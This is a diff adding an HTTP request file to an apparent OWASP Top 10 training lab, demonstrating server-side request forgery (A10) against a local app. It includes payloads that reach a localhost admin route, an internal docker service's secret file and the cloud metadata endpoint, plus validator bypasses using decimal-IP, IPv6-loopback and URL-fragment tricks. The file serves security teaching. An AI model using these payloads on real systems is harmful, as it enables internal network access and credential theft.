@@ -1,0 +1,33 @@
+### A10 — Server-Side Request Forgery
+### docker compose adds an internal-only target only reachable from the lab.
+
+@host = 127.0.0.1:3000
+
+### 1. Innocent-looking fetch
+GET http://{{host}}/a10/fetch?url=http://example.com/ HTTP/1.1
+Host: {{host}}
+
+### 2. Pivot to localhost — reach an admin route via the SSRF
+GET http://{{host}}/a10/fetch?url=http://127.0.0.1:3000/a01/admin HTTP/1.1
+Host: {{host}}
+
+### 3. Internal compose service (only resolvable via docker compose)
+GET http://{{host}}/a10/fetch?url=http://internal-only:9000/secret.txt HTTP/1.1
+Host: {{host}}
+
+### 4. Cloud metadata (won't resolve locally; demonstrates intent)
+GET http://{{host}}/a10/fetch?url=http://169.254.169.254/latest/meta-data/ HTTP/1.1
+Host: {{host}}
+
+### 5. Bypass attempts against the patched validator
+GET http://{{host}}/a10/patched/fetch?url=http://127.0.0.1/ HTTP/1.1
+Host: {{host}}
+
+GET http://{{host}}/a10/patched/fetch?url=http://2130706433/ HTTP/1.1
+Host: {{host}}
+
+GET http://{{host}}/a10/patched/fetch?url=http://[::1]/ HTTP/1.1
+Host: {{host}}
+
+GET http://{{host}}/a10/patched/fetch?url=http://example.com#@127.0.0.1/ HTTP/1.1
+Host: {{host}}
